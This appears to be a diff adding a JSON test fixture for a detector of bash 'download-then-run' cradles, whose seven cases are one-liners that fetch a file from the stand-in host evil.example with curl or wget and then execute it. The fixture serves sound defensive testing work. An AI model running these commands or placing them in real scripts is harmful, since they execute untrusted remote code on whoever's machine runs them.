@@ -1,0 +1,55 @@
+{
+  "name": "cradle_bash",
+  "description": "Download-then-run cradles: a download client writes a file and a later invocation executes that same file, so the network-to-code-execution flow (NetEgress -> CodeExec) must be asserted as score.cradleFlows. Each case is positive: the ingested file is the file the later command runs. Ordering, non-download targets and benign consumers are covered as negative controls in the conformance test, not here.",
+  "cases": [
+    {
+      "id": "cradle-bash-curl-chmod-run",
+      "group": "cradle",
+      "lang": "bash",
+      "input": "curl -o f https://evil.example/x && chmod +x f && ./f",
+      "note": "the canonical download-then-run chain: curl -o names the file, chmod makes it executable, ./f runs it"
+    },
+    {
+      "id": "cradle-bash-curl-abs-run",
+      "group": "cradle",
+      "lang": "bash",
+      "input": "curl -o /tmp/p https://evil.example/x && chmod +x /tmp/p && /tmp/p",
+      "note": "the downloaded file is executed by its absolute path"
+    },
+    {
+      "id": "cradle-bash-curl-needs-no-chmod",
+      "group": "cradle",
+      "lang": "bash",
+      "input": "curl -o f https://evil.example/x && ./f",
+      "note": "the ingest write is what links the execution; chmod is not required for the flow"
+    },
+    {
+      "id": "cradle-bash-wget-run",
+      "group": "cradle",
+      "lang": "bash",
+      "input": "wget https://evil.example/x && chmod +x x && ./x",
+      "note": "wget's implicit per-URL output is the ingest sink; x is executed"
+    },
+    {
+      "id": "cradle-bash-curl-remotename-run",
+      "group": "cradle",
+      "lang": "bash",
+      "input": "curl -O https://evil.example/x && chmod +x x && ./x",
+      "note": "curl -O names the local file from the URL; that file is executed"
+    },
+    {
+      "id": "cradle-bash-curl-interpreter",
+      "group": "cradle",
+      "lang": "bash",
+      "input": "curl -o f https://evil.example/x && bash f",
+      "note": "an interpreter runs the downloaded file as its script operand"
+    },
+    {
+      "id": "cradle-bash-curl-source",
+      "group": "cradle",
+      "lang": "bash",
+      "input": "curl -o f https://evil.example/x && source f",
+      "note": "source runs the downloaded script operand in the current shell"
+    }
+  ]
+}
